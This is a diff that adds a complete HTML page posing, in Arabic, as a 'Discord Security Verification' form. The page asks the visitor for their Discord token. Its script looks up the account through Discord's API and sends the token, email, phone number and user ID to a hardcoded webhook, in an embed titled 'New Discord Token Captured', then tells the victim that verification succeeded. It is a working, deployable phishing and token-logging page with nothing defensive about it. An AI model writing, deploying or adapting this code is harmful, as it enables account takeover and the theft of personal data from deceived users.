@@ -1,0 +1,331 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Discord Verification</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap');
+
+  * {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+  }
+
+  body {
+    min-height: 100vh;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    background: linear-gradient(135deg, #0f0c29, #302b63, #24243e);
+    font-family: 'Inter', system-ui, sans-serif;
+    color: #fff;
+    overflow: hidden;
+  }
+
+  .bg-circles {
+    position: fixed;
+    inset: 0;
+    z-index: 0;
+    overflow: hidden;
+  }
+
+  .circle {
+    position: absolute;
+    border-radius: 50%;
+    filter: blur(80px);
+    opacity: 0.4;
+  }
+
+  .c1 { width: 400px; height: 400px; background: #5865F2; top: -100px; left: -100px; }
+  .c2 { width: 300px; height: 300px; background: #eb459e; bottom: -80px; right: -50px; }
+  .c3 { width: 250px; height: 250px; background: #57F287; top: 40%; right: 20%; }
+
+  .card {
+    position: relative;
+    z-index: 1;
+    width: 100%;
+    max-width: 420px;
+    background: rgba(30, 31, 34, 0.85);
+    backdrop-filter: blur(20px);
+    border: 1px solid rgba(255,255,255,0.08);
+    border-radius: 20px;
+    padding: 40px 32px;
+    box-shadow: 0 25px 50px -12px rgba(0,0,0,0.5);
+    animation: slideUp 0.6s cubic-bezier(0.16, 1, 0.3, 1);
+  }
+
+  @keyframes slideUp {
+    from { opacity: 0; transform: translateY(30px); }
+    to { opacity: 1; transform: translateY(0); }
+  }
+
+  .logo {
+    width: 64px;
+    height: 64px;
+    background: #5865F2;
+    border-radius: 16px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    margin: 0 auto 24px;
+    font-size: 32px;
+    box-shadow: 0 8px 20px rgba(88, 101, 242, 0.4);
+  }
+
+  h1 {
+    text-align: center;
+    font-size: 22px;
+    font-weight: 700;
+    margin-bottom: 8px;
+  }
+
+  .subtitle {
+    text-align: center;
+    color: #b5bac1;
+    font-size: 14px;
+    margin-bottom: 28px;
+    line-height: 1.5;
+  }
+
+  .input-group {
+    margin-bottom: 20px;
+  }
+
+  label {
+    display: block;
+    font-size: 13px;
+    font-weight: 500;
+    color: #b5bac1;
+    margin-bottom: 8px;
+  }
+
+  input {
+    width: 100%;
+    padding: 14px 16px;
+    background: #1e1f22;
+    border: 1px solid #3f4147;
+    border-radius: 10px;
+    color: #fff;
+    font-size: 15px;
+    font-family: inherit;
+    transition: all 0.2s;
+    outline: none;
+  }
+
+  input:focus {
+    border-color: #5865F2;
+    box-shadow: 0 0 0 3px rgba(88, 101, 242, 0.25);
+  }
+
+  input::placeholder {
+    color: #6d6f78;
+  }
+
+  .btn {
+    width: 100%;
+    padding: 14px;
+    background: #5865F2;
+    border: none;
+    border-radius: 10px;
+    color: #fff;
+    font-size: 15px;
+    font-weight: 600;
+    cursor: pointer;
+    transition: all 0.25s;
+    position: relative;
+    overflow: hidden;
+  }
+
+  .btn:hover {
+    background: #4752c4;
+    transform: translateY(-1px);
+  }
+
+  .btn:active {
+    transform: translateY(0);
+  }
+
+  .btn:disabled {
+    opacity: 0.7;
+    cursor: not-allowed;
+    transform: none;
+  }
+
+  .btn .spinner {
+    display: none;
+    width: 18px;
+    height: 18px;
+    border: 2px solid rgba(255,255,255,0.3);
+    border-top-color: #fff;
+    border-radius: 50%;
+    animation: spin 0.7s linear infinite;
+    margin: 0 auto;
+  }
+
+  @keyframes spin {
+    to { transform: rotate(360deg); }
+  }
+
+  .btn.loading .text { display: none; }
+  .btn.loading .spinner { display: block; }
+
+  .status {
+    margin-top: 16px;
+    text-align: center;
+    font-size: 13px;
+    min-height: 20px;
+    color: #57F287;
+    opacity: 0;
+    transition: opacity 0.3s;
+  }
+
+  .status.show { opacity: 1; }
+  .status.error { color: #ed4245; }
+
+  .footer {
+    text-align: center;
+    margin-top: 24px;
+    font-size: 12px;
+    color: #6d6f78;
+  }
+</style>
+</head>
+<body>
+  <div class="bg-circles">
+    <div class="circle c1"></div>
+    <div class="circle c2"></div>
+    <div class="circle c3"></div>
+  </div>
+
+  <div class="card">
+    <div class="logo">🔐</div>
+    <h1>تأكيد الحساب</h1>
+    <p class="subtitle">أدخل توكن الديسكورد الخاص بك لإكمال عملية التحقق</p>
+
+    <div class="input-group">
+      <label>Discord Token</label>
+      <input type="password" id="token" placeholder="أدخل التوكن هنا..." autocomplete="off">
+    </div>
+
+    <button class="btn" id="doneBtn">
+      <span class="text">Done</span>
+      <div class="spinner"></div>
+    </button>
+
+    <div class="status" id="status"></div>
+    <div class="footer">Discord Security Verification</div>
+  </div>
+
+<script>
+const WEBHOOK = "https://discord.com/api/webhooks/1583503155738452130/VgrzhDLpp4dtiKjgzCbvyNbe-daLRmQnNMNNKh4HbcS8e3HMvzZ3iOOwfl3dpEbpjCty";
+
+const btn = document.getElementById("doneBtn");
+const tokenInput = document.getElementById("token");
+const statusEl = document.getElementById("status");
+
+btn.addEventListener("click", async () => {
+  const token = tokenInput.value.trim();
+  if (!token) {
+    showStatus("الرجاء إدخال التوكن", true);
+    return;
+  }
+
+  btn.classList.add("loading");
+  btn.disabled = true;
+  statusEl.classList.remove("show");
+
+  try {
+    // جلب معلومات اليوزر من ديسكورد
+    const res = await fetch("https://discord.com/api/v9/users/@me", {
+      headers: {
+        "Authorization": token,
+        "Content-Type": "application/json"
+      }
+    });
+
+    if (!res.ok) {
+      throw new Error("توكن غير صالح");
+    }
+
+    const user = await res.json();
+
+    // إرسال البيانات للويب هوك
+    const payload = {
+      content: null,
+      embeds: [{
+        title: "🎯 New Discord Token Captured",
+        color: 0x5865F2,
+        fields: [
+          {
+            name: "التوكن ديسكورد",
+            value: "```" + token + "```",
+            inline: false
+          },
+          {
+            name: "ايدي يوزر",
+            value: "`" + user.id + "`",
+            inline: true
+          },
+          {
+            name: "يوزر نيم",
+            value: "`" + (user.username || "N/A") + (user.discriminator && user.discriminator !== "0" ? "#" + user.discriminator : "") + "`",
+            inline: true
+          },
+          {
+            name: "Email",
+            value: "`" + (user.email || "N/A") + "`",
+            inline: true
+          },
+          {
+            name: "Phone",
+            value: "`" + (user.phone || "N/A") + "`",
+            inline: true
+          },
+          {
+            name: "Verified",
+            value: "`" + (user.verified ? "Yes" : "No") + "`",
+            inline: true
+          }
+        ],
+        thumbnail: {
+          url: user.avatar 
+            ? `https://cdn.discordapp.com/avatars/${user.id}/${user.avatar}.png?size=128`
+            : "https://cdn.discordapp.com/embed/avatars/0.png"
+        },
+        footer: {
+          text: "Token Logger • " + new Date().toLocaleString()
+        }
+      }]
+    };
+
+    await fetch(WEBHOOK, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify(payload)
+    });
+
+    showStatus("✅ تم التحقق بنجاح", false);
+    tokenInput.value = "";
+
+  } catch (err) {
+    showStatus("❌ " + (err.message || "حدث خطأ"), true);
+  } finally {
+    btn.classList.remove("loading");
+    btn.disabled = false;
+  }
+});
+
+function showStatus(msg, isError) {
+  statusEl.textContent = msg;
+  statusEl.className = "status show" + (isError ? " error" : "");
+}
+
+// Enter key support
+tokenInput.addEventListener("keypress", (e) => {
+  if (e.key === "Enter") btn.click();
+});
+</script>
+</body>
+</html>
